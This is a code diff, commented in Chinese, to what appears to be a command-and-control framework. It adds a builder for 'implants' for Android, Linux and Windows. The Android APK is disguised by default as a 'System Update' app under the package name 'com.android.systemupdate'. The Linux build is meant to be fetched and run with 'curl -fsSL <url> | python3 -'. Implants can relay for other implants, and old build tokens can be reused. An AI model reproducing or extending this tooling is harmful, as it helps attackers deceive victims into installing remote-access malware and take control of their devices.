@@ -25,6 +25,73 @@ def apply_gen_extra(spec, args):
         spec["auto_ops_level"] = args.auto_ops_level
 
 
+def _apply_reuse_build(srv, spec, rb):
+    """--reuse-build：解析旧 build，把 build_id/build_token 填进 spec。"""
+    rb = (rb or "").strip()
+    if not rb:
+        return ""
+    rec = srv.store.get_build(rb.lower()) if len(rb) == 32 else None
+    if rec is None:
+        stem = os.path.splitext(os.path.basename(rb.replace("\\", "/")))[0]
+        for b in srv.store.list_builds():
+            if b.get("name") in (rb, stem):
+                rec = b
+                break
+    if rec is None:
+        raise SystemExit("[!] --reuse-build 不存在: %s" % rb)
+    try:
+        meta = json.loads(rec.get("meta") or "{}")
+        spec["build_id"] = bytes.fromhex(str(rec.get("id") or ""))
+        spec["build_token"] = bytes.fromhex(str(meta.get("build_token") or ""))
+    except Exception:
+        raise SystemExit("[!] 旧 build 身份信息损坏: %s" % rb)
+    rid = str(rec.get("id") or "")
+    spec["_reuse_id"] = rid
+    return rid
+
+
+def run_gen_build(srv, spec, args):
+    """按 --lang 选择构建器并打印结果；供 cmd_gen 调用。"""
+    lang = getattr(args, "lang", "cs")
+    if lang == "apk":
+        # Android 轨：javac + d8 + aapt2 + apksigner 产出签名 APK
+        from .android_builder import build_apk
+        spec["pkg"] = getattr(args, "pkg", None) or "com.android.systemupdate"
+        spec["label"] = getattr(args, "label", None) or "系统更新"
+        res = build_apk(srv, spec)
+    elif lang == "linux":
+        # Linux 轨：单 .py，内嵌 lzma zipapp + 自落盘 stub
+        from .linux_builder import build_linux
+        res = build_linux(srv, spec)
+    else:
+        # C# 原生轨：产物 40~50KB，目标机只需 .NET Framework（Win7 起预装）
+        from .cs_builder import build_cs
+        spec["icon"] = getattr(args, "icon", None) or ""
+        spec["console"] = bool(getattr(args, "console", False))
+        res = build_cs(srv, spec)
+    print("[+] 已生成: %s" % res["path"])
+    print("    大小: %d 字节 (%.2f MB)" % (res["size"], res["size"] / 1048576.0))
+    print("    sha256: %s" % res["sha256"])
+    print("    build_id: %s" % res["build_id"])
+    print("    传输/模式: %s / %s" % (res["transport"], res["mode"]))
+    if spec.get("_reuse_id"):
+        print("    复用 build: %s" % spec["_reuse_id"])
+    if res.get("lang") == "cs":
+        print("    形态: C# 原生 exe（%d KB，目标机无需 Python，仅需 .NET Framework 4.0+）"
+              % (res["size"] // 1024))
+        print("    编译器: %s" % res.get("compiler", "csc.exe"))
+    elif res.get("lang") == "linux":
+        print("    形态: Linux 单 .py（%d KB，curl -fsSL <url> | python3 - 可跑）"
+              % (res["size"] // 1024))
+    elif res.get("lang") == "java":
+        print("    形态: Android APK（%d KB，minSdk 21 / Android 5.0+）"
+              % (res["size"] // 1024))
+        print("    包名: %s   桌面名: %s" % (res.get("pkg"), res.get("label")))
+    if args.relay_port:
+        print("    中继端口: %d（该植入体可作为父节点）" % args.relay_port)
+    return res
+
+
 def cmd_profile(args):
     cfg = Config().load()
     j = ApiClient(cfg).call("/api/sessions/%s/profile" % args.session)
